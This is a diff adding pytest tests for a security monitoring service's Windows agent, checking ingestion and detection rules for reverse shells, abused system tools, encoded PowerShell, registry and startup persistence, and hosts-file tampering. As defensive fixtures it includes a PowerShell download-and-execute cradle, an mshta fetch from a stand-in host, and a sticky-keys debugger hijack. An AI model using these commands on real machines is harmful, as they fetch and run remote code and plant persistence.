@@ -1,6 +1,7 @@
 """SEER agent endpoints: heartbeat, log ingestion, inventory, downloads."""
 
 import hashlib
+import json
 
 import pytest
 from fastapi.testclient import TestClient
@@ -181,7 +182,8 @@ def test_agent_cannot_send_other_log_types(env):
     client, admin, _ = env
     device = add_device(client, admin("a"))
 
-    for kind in ("firewall", "windows", "email", "generic"):
+    # "windows" is allowed: the Windows agent sends Event Log records.
+    for kind in ("firewall", "email", "generic"):
         response = client.post(
             "/api/v1/agent/ingest", headers=key(device),
             json=lines_payload(kind, ["x"]),
@@ -212,11 +214,11 @@ def test_agent_key_cannot_be_used_on_the_generic_ingest_endpoint(env):
 
     response = client.post(
         "/api/v1/ingest/linux_syslog", headers=key(device),
-        content=SSH_FAIL.format(n=1),
+        content=SSH_FAIL.format(n=1), 
     )
-    assert response.status_code == 403          
-    
-     
+    assert response.status_code == 403
+
+
 def test_revoked_agent_is_refused(env):
     client, admin, _ = env
     device = add_device(client, admin("a"))
@@ -249,7 +251,7 @@ def test_malformed_and_oversized_requests_are_refused(env):
     assert client.post("/api/v1/agent/ingest", headers=key(device), json={}).status_code == 400
     assert client.post(
         "/api/v1/agent/ingest", headers=key(device),
-        content=b"not json",
+        content=b"not json", 
     ).status_code == 400
 
     too_many = lines_payload("linux_syslog", ["x"] * 2000)
@@ -304,6 +306,97 @@ def test_download_endpoints(env, tmp_path, monkeypatch):
     assert checksum.startswith(hashlib.sha256(binary).hexdigest())
 
     assert client.get("/api/v1/agent/install.sh").text.startswith("#!/bin/sh")
+
+
+# ---------------------------------------------------------
+# Windows agent
+# ---------------------------------------------------------
+
+
+def windows_event(record_id, event_id, channel, data, computer="FINANCE-PC"):
+    """An event exactly as the Windows agent's collector sends it."""
+    return {
+        "log": json.dumps({
+            "EventID": event_id, "Channel": channel, "Computer": computer,
+            "ProviderName": "Microsoft-Windows-Security-Auditing",
+            "TimeCreated": "2026-12-12T10:15:30.1234567Z",
+            "EventRecordID": str(record_id), "EventData": data,
+        }),
+        "id": f"w:{channel}:{record_id}",
+    }
+
+
+def windows_payload(*events):
+    return {"batches": [{"source_type": "windows", "records": list(events)}]}
+
+
+def test_windows_agent_events_are_stored_and_judged(env):
+    client, admin, Session = env
+    device = add_device(client, admin("a"), name="finance-pc")
+
+    response = client.post("/api/v1/agent/ingest", headers=key(device), json=windows_payload(
+        windows_event(101, 4625, "Security", {
+            "TargetUserName": "alice", "IpAddress": "203.0.113.9", "LogonType": "3",
+        }),
+        windows_event(7, 4104, "Microsoft-Windows-PowerShell/Operational", {
+            "ScriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/a.ps1')",
+        }),
+    ))
+    assert response.status_code == 200, response.text
+    assert response.json()["stored"] == 2
+
+    db = Session()
+    events = {e.event_type: e for e in db.query(Event).all()}
+    assert events["authentication_failure"].source_ip == "203.0.113.9"
+    assert events["authentication_failure"].username == "alice"
+    assert events["authentication_failure"].data_source_id == device["id"]
+    assert events["powershell_script_block"].severity == 4
+
+    from app.models.alert import Alert
+    titles = [a.title.lower() for a in db.query(Alert).all()]
+    assert any("download" in t for t in titles), titles
+
+
+def test_windows_events_resent_after_a_network_error_are_not_duplicated(env):
+    client, admin, _ = env
+    device = add_device(client, admin("a"))
+    payload = windows_payload(windows_event(55, 4625, "Security", {"TargetUserName": "bob"}))
+
+    first = client.post("/api/v1/agent/ingest", headers=key(device), json=payload).json()
+    again = client.post("/api/v1/agent/ingest", headers=key(device), json=payload).json()
+
+    assert first["stored"] == 1
+    assert again["stored"] == 0 and again["duplicates"] == 1
+
+
+def test_malformed_windows_records_are_rejected_not_fatal(env):
+    client, admin, _ = env
+    device = add_device(client, admin("a"))
+
+    response = client.post("/api/v1/agent/ingest", headers=key(device), json=windows_payload(
+        {"log": "not json", "id": "w:1"},
+        {"log": "[1, 2]", "id": "w:2"},
+        {"log": json.dumps({"x": "y" * (70 * 1024)}), "id": "w:3"},
+        windows_event(9, 4625, "Security", {"TargetUserName": "carol"}),
+    ))
+    body = response.json()
+    assert response.status_code == 200
+    assert body["stored"] == 1 and body["rejected"] == 3
+
+
+def test_windows_installer_and_binary_are_served(env, tmp_path, monkeypatch):
+    client, _, _ = env
+    monkeypatch.setattr(agent_module, "DIST_DIR", tmp_path)
+    monkeypatch.setattr(agent_module, "AGENT_DIR", tmp_path)
+
+    (tmp_path / "install.ps1").write_text("# SEER Windows installer\n")
+    (tmp_path / "seer-agent-windows-amd64").write_bytes(b"MZ-fake-exe")
+
+    assert client.get("/api/v1/agent/install.ps1").text.startswith("# SEER Windows installer")
+
+    got = client.get("/api/v1/agent/download/windows-amd64")
+    assert got.status_code == 200 and got.content == b"MZ-fake-exe"
+    assert 'seer-agent-windows-amd64.exe' in got.headers["content-disposition"]
 
 
 # ---------------------------------------------------------
@@ -508,3 +601,173 @@ def test_heartbeat_carries_listening_ports_and_attribution(env):
     too_many = [{"proto": "tcp", "address": "0.0.0.0", "port": n} for n in range(201)]
     assert client.post("/api/v1/agent/heartbeat", headers=key(device),
                        json={"version": "x", "listeners": too_many}).status_code == 422
+
+
+# ---------------------------------------------------------
+# Windows network telemetry (the agent's Sysmon-3 equivalent)
+# ---------------------------------------------------------
+
+
+def win_connection(process, exe, remote="45.33.32.156", port=443, cmdline="", user="CORP\\bob"):
+    return parse("network_connection", {
+        "process": process, "pid": 4120, "exe": exe, "cmdline": cmdline, "user": user,
+        "proto": "tcp", "local_ip": "192.168.1.20", "local_port": 50321,
+        "remote_ip": remote, "remote_port": port, "state": "established",
+    })
+
+
+def test_cmd_owning_an_internet_connection_is_a_reverse_shell():
+    event = win_connection("cmd.exe", r"C:\Windows\System32\cmd.exe", port=4444)
+    assert event.signal.rule == "endpoint:reverse_shell" and event.severity == 5
+    assert event.username == "CORP\\bob"
+
+
+def test_windows_tools_attackers_abuse_calling_out_are_flagged():
+    for name in ("mshta.exe", "rundll32.exe", "regsvr32.exe", "certutil.exe", "msbuild.exe"):
+        event = win_connection(name, rf"C:\Windows\System32\{name}")
+        assert event.signal is not None and event.signal.rule == "endpoint:lolbin_network", name
+        assert event.severity == 4
+
+
+def test_powershell_calling_out_is_medium_and_high_when_hidden_or_encoded():
+    plain = win_connection("powershell.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                           cmdline="powershell.exe Install-Module PSReadLine")
+    assert plain.signal.rule == "endpoint:powershell_network" and plain.severity == 3
+
+    hidden = win_connection("powershell.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                            cmdline="powershell.exe -nop -w hidden -enc SQBFAFgA")
+    assert hidden.severity == 4
+
+
+def test_programs_in_public_or_temp_folders_calling_out():
+    public = win_connection("update.exe", r"C:\Users\Public\update.exe")
+    assert public.signal.rule == "endpoint:temp_program_network" and public.severity == 4
+
+    temp = win_connection("setup.exe", r"C:\Users\bob\AppData\Local\Temp\7zS1A2B\setup.exe")
+    assert temp.signal is not None and temp.severity == 3
+
+
+def test_ordinary_windows_traffic_stays_quiet():
+    for process, exe in (
+        ("chrome.exe", r"C:\Program Files\Google\Chrome\Application\chrome.exe"),
+        ("ms-teams.exe", r"C:\Program Files\WindowsApps\MSTeams\ms-teams.exe"),
+        ("svchost.exe", r"C:\Windows\System32\svchost.exe"),
+    ):
+        assert win_connection(process, exe).signal is None, process
+
+    # PowerShell talking to a machine on the local network is administration.
+    assert win_connection("powershell.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                          remote="192.168.1.10").signal is None
+
+
+def test_powershell_listening_on_a_port_is_a_bind_shell():
+    event = parse("listening_port_opened", {
+        "process": "powershell.exe", "pid": 8800, "exe": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+        "proto": "tcp", "address": "0.0.0.0", "port": 9001, "user": "CORP\\bob",
+    })
+    assert event.signal.rule == "endpoint:suspicious_listener"
+
+
+# ---------------------------------------------------------
+# Windows persistence (the agent's Sysmon 11-13 / Autoruns equivalent)
+# ---------------------------------------------------------
+
+
+def win_persistence(category, path, command="", target="", change="added"):
+    return parse("persistence_change", {
+        "platform": "windows", "category": category, "change": change,
+        "path": path, "command": command, "target": target or command,
+    })
+
+
+RUN = r"HKLM\Software\Microsoft\Windows\CurrentVersion\Run"
+
+
+def test_encoded_powershell_in_an_autorun_is_flagged():
+    event = win_persistence("registry_autorun", RUN + r"\Updater",
+                            "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA")
+    assert event.signal.rule == "persistence:suspicious_command" and event.severity >= 4
+    assert "T1547.001" in event.signal.mitre_techniques
+
+
+def test_system_hijacks_are_critical():
+    sticky = win_persistence(
+        "registry_autorun",
+        r"HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe\Debugger",
+        r"C:\Windows\System32\cmd.exe", change="added")
+    assert sticky.signal.rule == "persistence:system_hijack" and sticky.severity == 5
+
+    shell = win_persistence("registry_autorun", r"HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell",
+                            r"explorer.exe, C:\Users\Public\svc.exe", change="modified")
+    assert shell.severity == 5
+
+
+def test_autoruns_graded_by_where_the_program_lives():
+    public = win_persistence("registry_autorun", RUN + r"\Helper", r"C:\Users\Public\helper.exe")
+    assert public.signal.rule == "persistence:autorun_from_abused_folder" and public.severity == 4
+
+    appdata = win_persistence("registry_autorun", RUN + r"\Chat", r"C:\Users\bob\AppData\Local\Chat\chat.exe")
+    assert appdata.signal.rule == "persistence:new_autorun" and appdata.severity == 3
+
+    # A normal install: recorded, no alert.
+    installed = win_persistence("registry_autorun", RUN + r"\Acrobat",
+                                r'"C:\Program Files\Adobe\Acrobat\acrotray.exe"',
+                                target=r"C:\Program Files\Adobe\Acrobat\acrotray.exe")
+    assert installed.signal is None and installed.event_type == "persistence_change"
+
+    # Defender's own platform lives in ProgramData\Microsoft.
+    defender = win_persistence("windows_service", r"HKLM\SYSTEM\CurrentControlSet\Services\WinDefend",
+                               r'"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18\MsMpEng.exe"',
+                               target=r"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18\MsMpEng.exe")
+    assert defender.signal is None
+
+
+def test_a_service_from_a_users_folder_is_high():
+    event = win_persistence("windows_service", r"HKLM\SYSTEM\CurrentControlSet\Services\WinSync",
+                            r"C:\Users\bob\AppData\Roaming\winsync.exe",
+                            target=r"C:\Users\bob\AppData\Roaming\winsync.exe")
+    assert event.signal.rule == "persistence:new_autorun" and event.severity == 4
+
+
+def test_scheduled_task_running_mshta_from_the_web():
+    event = win_persistence("scheduled_task", r"\Updater", "mshta.exe http://198.51.100.9/a.hta", target="mshta.exe")
+    assert event.signal.rule == "persistence:suspicious_command" and event.severity >= 4
+
+
+def test_startup_folder_items():
+    program = win_persistence("startup_folder",
+                              r"C:\Users\bob\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\update.exe",
+                              target=r"C:\Users\bob\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\update.exe")
+    assert program.signal.rule == "persistence:startup_folder" and program.severity == 4
+
+    shortcut = win_persistence("startup_folder",
+                               r"C:\Users\bob\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\Notes.lnk",
+                               target=r"C:\Users\bob\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\Notes.lnk")
+    assert shortcut.severity == 3
+
+
+def test_removed_persistence_is_recorded_quietly():
+    event = win_persistence("registry_autorun", RUN + r"\Old", change="removed")
+    assert event.signal is None and event.severity == 1
+
+
+def test_executables_dropped_in_public_folders():
+    masked = parse("file_integrity_change", {
+        "platform": "windows", "category": "dropped_executable", "change": "added",
+        "path": r"C:\Users\Public\invoice.pdf.exe",
+    })
+    assert masked.signal.rule == "masqueraded_file_dropped" and masked.severity == 4
+
+    plain = parse("file_integrity_change", {
+        "platform": "windows", "category": "dropped_executable", "change": "added",
+        "path": r"C:\Users\Public\Libraries\tool.exe",
+    })
+    assert plain.signal.rule == "suspicious_file_drop"
+
+
+def test_hosts_file_change_is_flagged():
+    event = parse("file_integrity_change", {
+        "platform": "windows", "category": "hosts", "change": "modified",
+        "path": r"C:\Windows\System32\drivers\etc\hosts", "snippet": "10.66.6.6 login.mybank.com",
+    })
+    assert event.signal is not None and event.severity == 3
